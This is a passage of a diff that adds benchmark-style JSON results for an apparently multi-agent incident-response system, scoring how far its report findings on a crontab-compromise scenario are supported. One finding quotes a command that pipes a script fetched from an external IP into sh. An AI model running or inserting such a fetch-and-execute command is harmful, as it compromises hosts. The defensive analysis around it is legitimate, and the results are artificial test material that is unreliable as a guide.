+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 10.6
+    },
+    {
+      "scenario": "S12",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Unauthorized crontab modification and remote script execution",
+      "findings": 7,
+      "checked": 7,
+      "supported": 5,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An incident involving unauthorized crontab modification and remote script execution was detected on the user account www-data [F1, F3]. The activity indicates likely malicious activity involving an external server [F1, F4].",
+      "claims": [
+        "F1: Alert classified as 'Unauthorized crontab modification and remote script execution' with preliminary severity 'high'. An unauthorized crontab modification was made to execute a remote script via curl piped to sh, followed by outbound network connections and the creation of a suspicious file in /tmp, indicating likely malicious activity.",
+        "F2: Affected host: web01 - The targeted host where the crontab modification and script execution occurred.",
+        "F3: Affected user: www-data - The user account whose crontab was modified.",
+        "F4: Suspicious ip: 198.51.100.9 - External IP address hosting the remote script downloaded and executed via crontab.",
+        "F5: Suspicious command_line: curl -s http://198.51.100.9/x.sh | sh - Malicious command added to crontab to fetch and execute a remote script.",
+        "F6: Suspicious process: sh - Process started by cron to execute the downloaded payload.",
+        "F7: Suspicious file_path: /tmp/.k - New file created with execution permissions following the script execution."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 23.2
+    }
+  ],
+  "change_note": ""
+}
